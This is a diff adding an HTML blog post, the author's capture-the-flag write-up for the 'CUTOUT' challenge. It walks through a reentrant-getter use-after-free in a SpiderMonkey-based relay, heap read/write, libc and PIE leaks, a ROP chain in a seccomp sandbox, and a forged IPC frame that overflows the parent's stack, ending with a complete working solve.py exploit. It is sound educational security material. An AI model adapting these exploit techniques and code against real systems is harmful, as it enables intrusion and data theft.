@@ -1,0 +1,609 @@
+<!doctype html>
+<html lang="en-US">
+  <head>
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+
+    <title>CUTOUT (TU Delft CTF 2026) — Stale Blob Write in a SpiderMonkey Relay</title>
+    <meta name="description" content="Writeup for CUTOUT (TU Delft CTF 2026) — free the buffer Attachment.patch is about to write from inside a getter, turn the stale write into a 4 GiB blob, and send a forged IPC frame from a ROP chain in the sandboxed child to overflow the relay parent's stack">
+    <meta property="og:title" content="CUTOUT (TU Delft CTF 2026) — Stale Blob Write in a SpiderMonkey Relay" />
+    <meta property="og:locale" content="en_US" />
+    <meta property="og:type" content="article" />
+    <meta name="twitter:card" content="summary" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no">
+
+    <link href="https://fonts.googleapis.com/css2?family=Work+Sans:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <link rel="icon" type="image/jpeg" href="../avatar.jpg">
+
+    <style>
+      :root {
+        --bg: #121212;
+        --fg: #e0e0e0;
+        --accent: #61dafb;
+        --border: #333;
+        --muted: #a0a0a0;
+      }
+
+      * { box-sizing: border-box; }
+
+      body {
+        margin: 0;
+        padding: 0;
+        background: var(--bg);
+        color: var(--fg);
+        font-family: 'Work Sans', sans-serif;
+        line-height: 1.6;
+      }
+
+      a { color: var(--accent); text-decoration: none; }
+      a:hover { text-decoration: underline; }
+
+      .wrapper {
+        max-width: 768px;
+        margin: 0 auto;
+        padding: 2rem 1rem 3rem;
+      }
+
+      .site-header {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        margin-bottom: 3rem;
+      }
+      .site-title { font-weight: 700; font-size: 1.5rem; color: var(--fg); }
+      .site-logo { height: 48px; width: 48px; border-radius: 50%; object-fit: cover; }
+
+      .post { max-width: 768px; margin: 0 auto; }
+
+      .post-header h1 { margin: 0 0 0.5rem; font-size: 2rem; font-weight: 500; }
+      .post-subtitle { margin: 0 0 0.75rem; opacity: 0.8; font-size: 1rem; }
+      .post-meta {
+        margin: 0 0 1.5rem;
+        font-size: 0.9rem;
+        color: var(--muted);
+        display: flex;
+        flex-wrap: wrap;
+        gap: 0.75rem;
+      }
+      .post-tags { display: flex; flex-wrap: wrap; gap: 0.4rem; margin-top: 0.4rem; }
+      .tag {
+        font-size: 0.75rem;
+        padding: 0.15rem 0.5rem;
+        border-radius: 999px;
+        border: 1px solid var(--border);
+        background: rgba(255,255,255,0.02);
+      }
+
+      .post-toc {
+        margin: 2rem 0;
+        padding: 1rem 1.25rem;
+        border-radius: 0.75rem;
+        border: 1px solid var(--border);
+        background: #181818;
+      }
+      .post-toc-title {
+        margin: 0 0 0.5rem;
+        font-size: 0.95rem;
+        font-weight: 500;
+        text-transform: uppercase;
+        letter-spacing: 0.06em;
+        opacity: 0.8;
+      }
+      .post-toc ul { margin: 0; padding-left: 1.25rem; font-size: 0.95rem; }
+      .post-toc li { margin: 0.1rem 0; }
+
+      section + section { margin-top: 2rem; }
+      h2 { font-size: 1.4rem; margin-bottom: 0.5rem; font-weight: 500; }
+      h3 { font-size: 1.15rem; margin-bottom: 0.4rem; font-weight: 500; }
+      p { margin: 0 0 0.9rem; }
+      ul, ol { padding-left: 1.25rem; margin-top: 0; margin-bottom: 0.9rem; }
+
+      code {
+        font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", "Courier New", monospace;
+        font-size: 0.9rem;
+        background: rgba(255,255,255,0.04);
+        padding: 0.15rem 0.3rem;
+        border-radius: 0.25rem;
+      }
+
+      pre {
+        margin: 0 0 1.25rem;
+        padding: 0.85rem 1rem;
+        background: #0b0b0b;
+        border-radius: 0.5rem;
+        border: 1px solid #1f1f1f;
+        overflow-x: auto;
+      }
+      pre code { background: transparent; padding: 0; }
+
+      .note {
+        padding: 0.75rem 1rem;
+        border-radius: 0.5rem;
+        border: 1px solid var(--border);
+        background: #181818;
+        font-size: 0.92rem;
+        margin-bottom: 1rem;
+      }
+
+      .back-link { margin: 0 0 2rem; font-size: 0.95rem; }
+
+      .site-footer {
+        border-top: 1px solid var(--border);
+        margin-top: 3rem;
+        padding-top: 1rem;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+      }
+      .site-footer p { margin: 0; font-size: 0.9rem; opacity: 0.6; }
+    </style>
+  </head>
+  <body>
+    <div class="wrapper">
+
+      <header class="site-header">
+        <a href="/" class="site-title">Alexandru Hossu</a>
+        <img src="../avatar.jpg" alt="Logo" class="site-logo">
+      </header>
+
+      <article class="post">
+        <p class="back-link">← <a href="/blog/">Back to blog</a></p>
+
+        <header class="post-header">
+          <h1>CUTOUT (TU Delft CTF 2026) — Stale Blob Write in a SpiderMonkey Relay</h1>
+          <p class="post-subtitle">
+            A dead-drop relay that runs uploaded JavaScript filters in a forked SpiderMonkey 115 child
+            under seccomp. One native method caches a buffer pointer and its length, then calls back into
+            JavaScript through a getter — which can resize the buffer and put a new object in its place
+            before the write lands. That turns into read and write on the child's heap, a ROP chain inside
+            the sandbox, and a forged IPC frame that overflows a stack buffer in the unsandboxed parent.
+          </p>
+          <p class="post-meta">
+            <span>pwn • Linux • SpiderMonkey</span>
+            <span>TU Delft CTF 2026</span>
+            <span>Challenge by Alexandru Hossu</span>
+          </p>
+          <div class="post-tags">
+            <span class="tag">SpiderMonkey</span>
+            <span class="tag">Sandbox Escape</span>
+            <span class="tag">Use-After-Free</span>
+            <span class="tag">ROP</span>
+            <span class="tag">seccomp</span>
+          </div>
+        </header>
+
+        <nav class="post-toc">
+          <p class="post-toc-title">On this page</p>
+          <ul>
+            <li><a href="#setup">Challenge setup</a></li>
+            <li><a href="#relay">Step 1 — the relay and its sandbox</a></li>
+            <li><a href="#bug">Step 2 — the reentrant patch</a></li>
+            <li><a href="#rw">Step 3 — from one length to arbitrary read/write</a></li>
+            <li><a href="#child">Step 4 — leaks and a ROP chain in the child</a></li>
+            <li><a href="#parent">Step 5 — the log line that overflows the parent</a></li>
+            <li><a href="#solve">Step 6 — solve.py</a></li>
+            <li><a href="#env">Why the first run.sh leaked the flag</a></li>
+          </ul>
+        </nav>
+
+        <section id="setup">
+          <h2>Challenge setup</h2>
+          <p>The relay listens on TCP port 1337, one private instance per team. The handout has the relay binary, <code>siftd</code> (x86-64, PIE, not stripped), together with its source, the exact <code>libc.so.6</code>, <code>ld-linux-x86-64.so.2</code> and <code>libmozjs-115.so.0</code> it runs with remotely, and the Docker setup that starts it.</p>
+          <p>The README gives a courier login, <code>courier</code> / <code>sigilcraft</code>, and says the control directory is off limits. The protocol is line based:</p>
+          <pre><code>CUTOUT sync relay 2.3 ready
+AUTH courier sigilcraft          -&gt; OK
+FILTER &lt;n&gt;                       -&gt; then n bytes of JavaScript, up to 256 KiB
+RUN                              -&gt; LOG ..., EMIT ..., DONE</code></pre>
+          <p><code>run.sh</code> lays out the box before starting the relay:</p>
+          <pre><code>#!/bin/sh
+cd /chall
+[ -z "$FLAG" ] &amp;&amp; FLAG="TUDCTF{fake_flag_for_testing}"
+mkdir -p /srv/cutout/keys /srv/cutout/docs/control /srv/cutout/docs/courier
+chmod 700 /srv/cutout/keys /srv/cutout/docs/control
+printf 'sigilcraft\n' &gt; /srv/cutout/keys/courier
+printf 'OPERATION SIGILCRAFT - CONTROL ROSTER\n%s\n' "$FLAG" &gt; /srv/cutout/docs/control/roster
+chmod 400 /srv/cutout/docs/control/roster
+printf 'Dead-drop alpha acknowledged. Package transit window: 72 hours.\n' \
+    &gt; /srv/cutout/docs/courier/transit-alpha
+unset FLAG
+exec socat TCP-LISTEN:1337,reuseaddr,fork EXEC:./siftd</code></pre>
+          <p>The flag is the second line of <code>/srv/cutout/docs/control/roster</code>, mode <code>0400</code> in a <code>0700</code> directory. The Dockerfile has no <code>USER</code>, so everything in the container runs as root and those permissions stop nobody. What keeps the filter away from the roster is the sandbox.</p>
+        </section>
+
+        <section id="relay">
+          <h2>Step 1 — the relay and its sandbox</h2>
+          <p>socat forks a fresh <code>siftd</code> for every connection, and every <code>RUN</code> forks again:</p>
+          <pre><code>socat TCP-LISTEN:1337,fork
+ `- socat (per connection)
+     `- ./siftd        relay parent, fd 0/1 = socat, relaying the player's connection
+          `- ./siftd   sandbox child, one per RUN, fd 0-2 = /dev/null, fd 4 = socketpair to the parent</code></pre>
+          <p>The child starts SpiderMonkey with a 64 MiB context, defines <code>log</code>, <code>emit</code>, <code>fetch</code> and an <code>Attachment</code> class, then calls <code>lock_down()</code> and evaluates the filter. The parent arms <code>alarm(20)</code> and reads frames from the socketpair until it closes.</p>
+          <p><code>lock_down()</code> installs a seccomp filter with <code>SCMP_ACT_KILL_PROCESS</code> as the default and 29 allowed syscalls:</p>
+          <pre><code>read write close mmap mprotect munmap brk rt_sigaction rt_sigprocmask rt_sigreturn
+sched_yield mremap madvise nanosleep getpid exit gettimeofday sigaltstack gettid futex
+sched_getaffinity restart_syscall clock_gettime clock_nanosleep exit_group set_robust_list
+getrandom membarrier rseq</code></pre>
+          <p>No <code>open</code>, no <code>openat</code>, no <code>execve</code>, no <code>socket</code>. Whatever code the child's main thread runs, the roster is out of its reach — all it can do is talk to the parent, which is not under the filter at all.</p>
+          <p>Every frame between the two starts with a 4-byte header:</p>
+          <pre><code>struct ipc_hdr {
+    uint8_t op;
+    uint8_t taglen;
+    uint16_t len;
+} __attribute__((packed));</code></pre>
+          <p>The parent's loop checks one field of it:</p>
+          <pre><code>    for (;;) {
+        struct ipc_hdr h;
+        if (ipc_read_full(sv[0], &amp;h, sizeof h) &lt; 0) break;
+        if (h.len &gt; IPC_BODY_MAX) break;
+        if (ipc_read_full(sv[0], g_ipc_buf, (size_t)h.taglen + h.len) &lt; 0) break;
+        if (h.op == IPC_LOG) {
+            relay_log(&amp;h, g_ipc_buf);</code></pre>
+          <p><code>h.len</code> is capped at 480. <code>h.taglen</code> is a <code>uint8_t</code> and nothing checks it — the child's own <code>ipc_send</code> clamps tags to 16 bytes, and the parent trusts it to.</p>
+          <p><code>fetch()</code> is the legitimate way to read a document. The parent serves it only from <code>/srv/cutout/docs/courier/</code>, with names limited to <code>[a-z0-9-]</code> and <code>O_NOFOLLOW</code> on the open. A probe filter shows the walls:</p>
+          <pre><code>EMIT transit-alpha: Dead-drop alpha acknowledged. Package transit window: 72 hours.
+EMIT roster: null
+EMIT ../control/roster: null
+EMIT control: null
+LOG [AAAAAAAAAAAAAAAA] long tag
+EMIT read+valueOf shrink: Error: read out of range
+EMIT write+valueOf shrink: Error: write out of range
+EMIT patch returned 8, V.length = 4294967295 (0xffffffff)
+LOG [error] Error: probe end</code></pre>
+          <p>The courier's own document comes back — every path toward <code>control</code> is <code>null</code>. A 300-character tag is clamped to 16. Shrinking an <code>Attachment</code> from a <code>valueOf</code> during <code>read</code> or <code>write</code> is caught. The second-to-last line is the bug.</p>
+        </section>
+
+        <section id="bug">
+          <h2>Step 2 — the reentrant patch</h2>
+          <p>An <code>Attachment</code> is a JS object in front of a heap-allocated <code>Blob</code>, with <code>read</code>, <code>write</code>, <code>resize</code>, <code>text</code> and <code>patch</code>. The <code>Blob</code> is 24 bytes — <code>{ uint8_t* data; size_t len; size_t cap; }</code>. <code>patch</code> copies a <code>Uint8Array</code> into the blob at an offset:</p>
+          <pre><code>static bool blob_patch(JSContext* cx, unsigned argc, JS::Value* vp) {
+    JS::CallArgs args = JS::CallArgsFromVp(argc, vp);
+    JS::RootedObject self(cx);
+    Blob* b = blob_this(cx, args, &amp;self);
+    if (!b) return false;
+    if (!args.get(0).isObject()) {
+        JS_ReportErrorASCII(cx, "patch expects an options object");
+        return false;
+    }
+    JS::RootedObject opts(cx, &amp;args[0].toObject());
+    uint8_t* base = b-&gt;data;
+    size_t limit = b-&gt;len;
+
+    JS::RootedValue dv(cx);
+    if (!JS_GetProperty(cx, opts, "data", &amp;dv)) return false;
+    JS::RootedObject src(cx);
+    if (!source_bytes(cx, dv, &amp;src)) return false;
+
+    uint32_t off = 0, skip = 0;
+    if (!opt_u32(cx, opts, "offset", &amp;off)) return false;
+    if (!opt_u32(cx, opts, "skip", &amp;skip)) return false;
+
+    JS::AutoCheckCannotGC nogc;
+    size_t n;
+    bool shared;
+    uint8_t* p;
+    js::GetUint8ArrayLengthAndData(src, &amp;n, &amp;shared, &amp;p);
+    if (skip &gt; n) {
+        JS_ReportErrorASCII(cx, "skip out of range");
+        return false;
+    }
+    p += skip;
+    n -= skip;
+    if (off &gt; limit || n &gt; limit - off) {
+        JS_ReportErrorASCII(cx, "patch out of range");
+        return false;
+    }
+    memcpy(base + off, p, n);
+    args.rval().setNumber((double)n);
+    return true;
+}</code></pre>
+          <p><code>base</code> and <code>limit</code> are read from the blob first. Then come three property reads, of <code>data</code>, <code>offset</code> and <code>skip</code>, and each one can run filter code — a getter or a <code>Proxy</code> trap on any of them, or a <code>valueOf</code> on <code>offset</code> and <code>skip</code>, which are converted to integers.</p>
+          <p>The bounds check and the <code>memcpy</code> at the end use the cached values. The binary does the same — <code>blob_patch</code> loads <code>data</code> and <code>len</code> before its first <code>JS_GetProperty</code> call and never reloads them. <code>read</code>, <code>write</code> and <code>resize</code> fetch the blob again after converting their arguments, which is why the probe's <code>valueOf</code> tricks failed on them.</p>
+          <p>The trigger is five lines:</p>
+          <pre><code>var a = new Attachment(24);
+var V = null;
+var ff = new Uint8Array(8); ff.fill(0xff, 0, 4);
+a.patch({ data: ff, get offset() { a.resize(4096); V = new Attachment(64); return 8; } });
+if (V.length &lt; 0x10000) throw new Error("stage1 failed len=" + V.length);</code></pre>
+          <p><code>a</code>'s buffer is a 24-byte malloc, a <code>0x20</code> chunk, and <code>patch</code> caches its address and a limit of 24. The <code>offset</code> getter grows <code>a</code> to 4,096 bytes, so <code>realloc</code> moves it and the old chunk goes to tcache.</p>
+          <p><code>new Attachment(64)</code> then allocates its 24-byte <code>Blob</code> first, and tcache hands back the same chunk. <code>V</code>'s header now sits where <code>patch</code> is about to write.</p>
+          <p>The getter returns 8, the bounds check passes against the stale limit, and <code>memcpy</code> writes <code>ff ff ff ff 00 00 00 00</code> at <code>base + 8</code> — exactly <code>V</code>'s <code>len</code>:</p>
+          <pre><code>EMIT patch returned 8, V.length = 4294967295 (0xffffffff)</code></pre>
+          <p><code>read</code> and <code>write</code> check offsets only against <code>len</code>. <code>V</code> is now a window of 4 GiB, forward from its 64-byte buffer, over the glibc malloc heap — not the JS heap, so no SpiderMonkey internals are involved from here on.</p>
+        </section>
+
+        <section id="rw">
+          <h2>Step 3 — from one length to arbitrary read/write</h2>
+          <p>A forward window is not yet an address. The filter sprays 3,000 <code>Attachment(24)</code> objects, which puts 3,000 <code>Blob</code> headers on the heap — a plausible pointer followed by <code>24, 24</code>. A forward scan through <code>V</code> looks for that pattern:</p>
+          <pre><code>if (u64(d, j + 8) != 24n || u64(d, j + 16) != 24n) continue;
+var dp = u64(d, j);
+if (dp &lt; 0x10000n || dp &gt; 0x800000000000n) continue;
+var off = scan_pos + j;
+V.write(off + 8, p64(BigInt(marker)));</code></pre>
+          <p>A header found in memory does not say which JS object owns it. The filter writes a marker into its <code>len</code> and asks every sprayed object for <code>.length</code>, and the one that answers with the marker is the owner. Then the length goes back to 24.</p>
+          <p>Three markers, <code>0x5151</code>, <code>0x5252</code> and <code>0x5353</code>, give three handles with a role each:</p>
+          <pre><code>T    length and capacity set to 0x7fffffff, data pointer rewritten at will
+B    resized later to leak a libc pointer
+RD   a 1 KiB buffer that will hold the forged frame</code></pre>
+          <p>Aiming <code>T</code> is one write through <code>V</code> — absolute read and write anywhere:</p>
+          <pre><code>function aim(addr) { V.write(th.off, p64(addr)); }
+function rd(addr, n) { aim(addr); return T.read(0, n); }
+function rd64(addr) { return u64(rd(addr, 8), 0); }
+function wr(addr, bytes) { aim(addr); T.write(0, bytes); }</code></pre>
+        </section>
+
+        <section id="child">
+          <h2>Step 4 — leaks and a ROP chain in the child</h2>
+          <p>libc comes from malloc's own bins. <code>B</code> grows to <code>0x900</code> bytes, a <code>0x910</code> chunk too big for tcache, a guard <code>Attachment(0x900)</code> keeps it from merging into the top chunk, and <code>RD</code> becomes 1 KiB.</p>
+          <p>Then <code>B</code> grows again, to <code>0x4000</code>. <code>realloc</code> moves it and frees the <code>0x910</code> chunk into the unsorted bin. An allocation before the filter reads it sorts the chunk into its large bin, so its <code>fd</code> points at that bin's head inside <code>main_arena</code> — <code>libc+0x205050</code> in most runs with the handout libc. The exact address does not matter. Rounding down and walking back a page at a time until the first eight bytes read <code>7f 45 4c 46 02 01 01 03</code> gives the libc base.</p>
+          <p>The rest follows from libc. <code>environ</code>, at <code>libc+0x20bd58</code>, points at the child's <code>envp</code> on its stack. Past the <code>envp</code> pointer array and its <code>NULL</code> terminator comes the auxiliary vector, and its <code>AT_ENTRY</code> entry minus <code>siftd</code>'s entry point, <code>0x3f70</code>, is the PIE base.</p>
+          <p>Below <code>environ</code>, the filter searches the stack for <code>pie+0x4388</code>, the return address of <code>call sandbox_main</code> in <code>run_filter</code>. That slot is where the child will return when the script ends.</p>
+          <p><code>run_filter</code>'s own frame starts right above that slot, and it keeps its stack canary at <code>[rsp+0x18]</code>. <code>g_ipc</code>, the child's end of the socketpair, is a static <code>int</code> at <code>pie+0x9010</code>, and it holds 4.</p>
+          <p>Overwriting that return address gives code execution without touching the JIT:</p>
+          <pre><code>var chain = [
+    RET,
+    POP_RDI, BigInt(ipc_fd),
+    POP_RSI, rd_ptr,
+    POP_RDX5, BigInt(msg.length), 0n, 0n, 0n, 0n,
+    POP_RAX, 1n,
+    SYSCALL,
+    POP_RDI, 0n,
+    POP_RAX, 231n,
+    SYSCALL,
+];</code></pre>
+          <p><code>write(4, rd_ptr, 739)</code>, then <code>exit_group(0)</code> — both on the allow list. When the script returns, <code>sandbox_main</code> passes its own canary check, which sits below the overwritten slot, and returns into the chain.</p>
+          <p>The raw <code>write</code> skips <code>ipc_send</code> and its 16-byte tag clamp — the 739 bytes in <code>RD</code> reach the parent unclamped.</p>
+        </section>
+
+        <section id="parent">
+          <h2>Step 5 — the log line that overflows the parent</h2>
+          <p>A <code>LOG</code> frame ends up in <code>relay_log</code>:</p>
+          <pre><code>static void relay_log(const struct ipc_hdr* h, const uint8_t* payload) {
+    char line[IPC_TAG_MAX + IPC_BODY_MAX + 8];
+    char* p = line;
+    *p++ = '[';
+    p = put(p, payload, h-&gt;taglen);
+    *p++ = ']';
+    *p++ = ' ';
+    p = put(p, payload + h-&gt;taglen, h-&gt;len);
+    *p++ = '\n';
+    out("LOG ");
+    ipc_write_full(1, line, (size_t)(p - line));
+}</code></pre>
+          <p><code>line</code> is 16 + 480 + 8 = 504 bytes, sized for a clamped tag. With <code>taglen</code> at 255 and <code>len</code> at 480, <code>relay_log</code> writes 1 + 255 + 2 + 480 + 1 = 739 bytes — 235 past the end. In the binary the canary sits at <code>line+0x1f8</code>, saved <code>rbx</code> at <code>+0x200</code> and the return address at <code>+0x208</code>.</p>
+          <p>The parent's addresses and canary are already known — the child is a plain <code>fork</code> of the parent, so its ASLR layout, its stack and its TLS canary are the same.</p>
+          <p>The parent calls <code>relay_log</code> from <code>run_filter</code> with the same stack pointer the child had at <code>call sandbox_main</code>. The child's <code>sandbox_main</code> return slot and the parent's <code>relay_log</code> return slot are the same address, and <code>line</code> is that address minus <code>0x208</code>.</p>
+          <p>The frame is an image of <code>line</code> after the copy:</p>
+          <pre><code>line+0x1f8   canary, restored
+line+0x200   saved rbx = 0
+line+0x208   pop rdi; ret
+             &amp;cmd
+             ret
+             system
+             pop rdi; ret
+             0
+             exit
+line+0x240   "cat /srv/cutout/docs/control/roster\0"</code></pre>
+          <p>The tag carries <code>line[1..255]</code> and the body <code>line[258..737]</code>. <code>relay_log</code> writes the <code>[</code>, the <code>] </code> and the final newline itself. The lone <code>ret</code> before <code>system</code> moves the stack to the alignment a function expects on entry.</p>
+          <p>The parent passes its canary check, returns into the chain and runs <code>system</code>. The shell inherits fd 1, which socat relays to the player — the roster goes straight back over the wire, after the overflowing log line. Runs of <code>A</code> are shortened here:</p>
+          <pre><code>b'CUTOUT sync relay 2.3 ready\nOK\nOK\nLOG [AAAA...255 A...A] AAAA...\x00+\x19\xd9"\x10#\x08\x00\x00\x00\x00\x00\x00\x00\x00\x8d t\x19\xacx\x00\x00`\x85`\xed\xfd\x7f\x00\x00\x92\xeae\x19\xacx\x00\x00P\xe7h\x19\xacx\x00\x00\x8d t\x19\xacx\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\xa0\xdbg\x19\xacx\x00\x00cat /srv/cutout/docs/control/roster\x00AAAA...\nOPERATION SIGILCRAFT - CONTROL ROSTER\nTUDCTF{...}\n'</code></pre>
+          <p>The canary, the zero <code>rbx</code> and the chain are all readable in the middle of it. The parent never prints <code>DONE</code> — <code>exit</code> ends it.</p>
+        </section>
+
+        <section id="solve">
+          <h2>Step 6 — solve.py</h2>
+          <p>The script logs in as the courier, uploads the filter, sends <code>RUN</code> and greps the reply for the flag. All of the exploit is in the JavaScript string — 4,666 bytes of it.</p>
+          <pre><code>#!/usr/bin/env python3
+import re
+import socket
+import sys
+
+EXPLOIT_JS = """\
+function u64(b, o) { var v = 0n; for (var i = 7; i &gt;= 0; i--) v = (v &lt;&lt; 8n) | BigInt(b[o + i]); return v; }
+function p64(v) { var b = new Uint8Array(8); for (var i = 0; i &lt; 8; i++) { b[i] = Number(v &amp; 0xffn); v &gt;&gt;= 8n; } return b; }
+function hx(v) { return "0x" + v.toString(16); }
+function put64(buf, off, v) { buf.set(p64(v), off); }
+
+var a = new Attachment(24);
+var V = null;
+var ff = new Uint8Array(8); ff.fill(0xff, 0, 4);
+a.patch({ data: ff, get offset() { a.resize(4096); V = new Attachment(64); return 8; } });
+if (V.length &lt; 0x10000) throw new Error("stage1 failed len=" + V.length);
+
+var spray = [];
+for (var i = 0; i &lt; 3000; i++) spray.push(new Attachment(24));
+
+var scan_pos = 0;
+function grab(marker) {
+    var STEP = 0x1000;
+    for (; scan_pos &lt; 0x1000000; scan_pos += STEP) {
+        var d = V.read(scan_pos, STEP + 24);
+        for (var j = 0; j &lt; STEP; j += 8) {
+            if (d[j + 8] != 24 || d[j + 16] != 24) continue;
+            if (u64(d, j + 8) != 24n || u64(d, j + 16) != 24n) continue;
+            var dp = u64(d, j);
+            if (dp &lt; 0x10000n || dp &gt; 0x800000000000n) continue;
+            var off = scan_pos + j;
+            V.write(off + 8, p64(BigInt(marker)));
+            for (var k = 0; k &lt; spray.length; k++) {
+                if (spray[k] !== null &amp;&amp; spray[k].length == marker) {
+                    var obj = spray[k];
+                    spray[k] = null;
+                    V.write(off + 8, p64(24n));
+                    scan_pos += j + 8;
+                    scan_pos -= scan_pos % 8;
+                    return { off: off, obj: obj };
+                }
+            }
+            V.write(off + 8, p64(24n));
+        }
+    }
+    throw new Error("grab failed");
+}
+function data_ptr(h) { return u64(V.read(h.off, 8), 0); }
+
+var th = grab(0x5151), bh = grab(0x5252), rh = grab(0x5353);
+var T = th.obj, B = bh.obj, RD = rh.obj;
+V.write(th.off + 8, p64(0x7fffffffn));
+V.write(th.off + 16, p64(0x7fffffffn));
+var t_orig = data_ptr(th);
+
+function aim(addr) { V.write(th.off, p64(addr)); }
+function rd(addr, n) { aim(addr); return T.read(0, n); }
+function rd64(addr) { return u64(rd(addr, 8), 0); }
+function wr(addr, bytes) { aim(addr); T.write(0, bytes); }
+
+B.resize(0x900);
+var guard_blob = new Attachment(0x900);
+var b_old = data_ptr(bh);
+RD.resize(0x400);
+var rd_ptr = data_ptr(rh);
+
+B.resize(0x4000);
+var libc = rd64(b_old) &amp; ~0xfffn;
+while (rd64(libc) != 0x3010102464c457fn) libc -= 0x1000n;
+
+var env_arr = rd64(libc + 0x20bd58n);
+var p = env_arr;
+var guard = 0;
+while (rd64(p) != 0n &amp;&amp; guard++ &lt; 2000) p += 8n;
+p += 8n;
+var pie = 0n;
+for (var ii = 0; ii &lt; 128; ii++) {
+    var atype = rd64(p);
+    if (atype == 0n) break;
+    if (atype == 9n) { pie = rd64(p + 8n) - 0x3f70n; break; }
+    p += 16n;
+}
+if (pie == 0n) throw new Error("AT_ENTRY not found");
+
+var CHILD_RET = pie + 0x4388n;
+var ret_loc = 0n;
+outer:
+for (var base2 = env_arr - 0x1200n; base2 &gt; env_arr - 0x30000n; base2 -= 0x1200n) {
+    var stk = rd(base2, 0x1200);
+    for (var jj = 0; jj + 8 &lt;= 0x1200; jj += 8) {
+        if (u64(stk, jj) == CHILD_RET) { ret_loc = base2 + BigInt(jj); break outer; }
+    }
+}
+if (ret_loc == 0n) throw new Error("return slot not found");
+
+var frame = ret_loc + 8n;
+var canary = rd64(frame + 0x18n);
+if ((canary &amp; 0xffn) != 0n || canary == 0n) throw new Error("bad canary " + hx(canary));
+var ipc_fd = Number(rd64(pie + 0x9010n));
+
+var POP_RDI = libc + 0x10c08dn;
+var POP_RSI = libc + 0x110b7dn;
+var POP_RDX5 = libc + 0xb513cn;
+var POP_RAX = libc + 0xdd337n;
+var SYSCALL = libc + 0x99096n;
+var RET = libc + 0x28a92n;
+var SYSTEM = libc + 0x58750n;
+var EXIT = libc + 0x47ba0n;
+
+var TAG = 255, LEN = 480;
+var line = frame - 0x210n;
+var img = new Uint8Array(1 + TAG + 2 + LEN);
+img.fill(0x41);
+var cmd = "cat /srv/cutout/docs/control/roster";
+var CMD_OFF = 0x208 + 7 * 8;
+put64(img, 0x1f8, canary);
+put64(img, 0x200, 0n);
+var bchain = [POP_RDI, line + BigInt(CMD_OFF), RET, SYSTEM, POP_RDI, 0n, EXIT];
+for (var k = 0; k &lt; bchain.length; k++) put64(img, 0x208 + 8 * k, bchain[k]);
+for (var k = 0; k &lt; cmd.length; k++) img[CMD_OFF + k] = cmd.charCodeAt(k);
+img[CMD_OFF + cmd.length] = 0;
+
+var msg = new Uint8Array(4 + TAG + LEN);
+msg[0] = 1; msg[1] = TAG; msg[2] = LEN &amp; 0xff; msg[3] = LEN &gt;&gt; 8;
+msg.set(img.subarray(1, 1 + TAG), 4);
+msg.set(img.subarray(3 + TAG), 4 + TAG);
+wr(rd_ptr, msg);
+
+var chain = [
+    RET,
+    POP_RDI, BigInt(ipc_fd),
+    POP_RSI, rd_ptr,
+    POP_RDX5, BigInt(msg.length), 0n, 0n, 0n, 0n,
+    POP_RAX, 1n,
+    SYSCALL,
+    POP_RDI, 0n,
+    POP_RAX, 231n,
+    SYSCALL,
+];
+var rop = new Uint8Array(chain.length * 8);
+for (var ci = 0; ci &lt; chain.length; ci++) put64(rop, ci * 8, chain[ci]);
+wr(ret_loc, rop);
+"""
+
+
+def main():
+    host = sys.argv[1] if len(sys.argv) &gt; 1 else "localhost"
+    port = int(sys.argv[2]) if len(sys.argv) &gt; 2 else 1337
+
+    s = socket.create_connection((host, port))
+    s.settimeout(40)
+
+    f = s.makefile("rb")
+    banner = f.readline()
+    assert b"CUTOUT" in banner, banner
+
+    s.sendall(b"AUTH courier sigilcraft\n")
+    assert f.readline().strip() == b"OK", "auth failed"
+
+    payload = EXPLOIT_JS.encode()
+    s.sendall(b"FILTER %d\n" % len(payload) + payload)
+    assert f.readline().strip() == b"OK", "filter rejected"
+
+    s.sendall(b"RUN\n")
+    data = b""
+    try:
+        while b"DONE\n" not in data:
+            chunk = s.recv(4096)
+            if not chunk:
+                break
+            data += chunk
+    except Exception:
+        pass
+    s.close()
+
+    m = re.search(rb"TUDCTF\{[^}\n]*\}", data)
+    if not m:
+        print("[!] exploit did not produce a flag", file=sys.stderr)
+        return 1
+    print(m.group(0).decode())
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())</code></pre>
+          <p>Run against the handout's own Docker setup:</p>
+          <pre><code>python3 solve.py localhost 1337</code></pre>
+          <p>Expected output:</p>
+          <pre><code>TUDCTF{...}</code></pre>
+          <p>Locally the same filter succeeded in 91 of 100 runs, at 0.1 to 0.3 seconds each. Every failure was a child crash at a zero or page-aligned address, and the only step that reads page-aligned addresses is the libc page walk — consistent with a bin that was not empty, so <code>fd</code> pointed into the heap. The parent survives a crashed child and prints <code>DONE</code>, so another <code>RUN</code>, or another run of the script, is enough.</p>
+          <div class="note">
+            Stage 1 depends on the filter source. The bare trigger, padded with a comment, worked at 300 to 1,000 and 3,700 to 6,800 bytes and failed at 1,100 to 3,600 and 6,900 to 8,000 with <code>stage1 failed len=64</code> — and a variant with a few extra string literals failed at the same size as the working solve. The shipped JavaScript works as it is. Edits may need different padding, and they make the libc page walk crash more often too.
+          </div>
+        </section>
+
+        <section id="env">
+          <h2>Why the first run.sh leaked the flag</h2>
+          <p>On the platform, <code>inject_env</code> hands the container its team's flag in the <code>FLAG</code> environment variable, and <code>run.sh</code> writes it into the roster. The first version of <code>run.sh</code> stopped there, without the <code>unset FLAG</code> line.</p>
+          <p>The variable stayed exported. <code>exec socat</code> passed it to <code>siftd</code>, and <code>fork</code> passed it to every sandbox child, into the child's own <code>envp</code>. The exploit above already reads <code>environ</code> to find the auxiliary vector, so the flag was one string scan and one <code>emit()</code> away, with no forged frame and no escape from the sandbox.</p>
+          <p>That was caught before release, by reading <code>/proc/&lt;child&gt;/environ</code> in a freshly built image, and fixed with the <code>unset FLAG</code> line. The exploit, cut right after the <code>environ</code> read and turned into an environment scan, shows the difference. Against an image with the first <code>run.sh</code> it finds <code>FLAG</code> as the sixth of 13 variables, and against the fixed one it goes through all 12 and finds nothing.</p>
+          <p>Five runs each, same result every time. The played version had the fix.</p>
+          <div class="note">
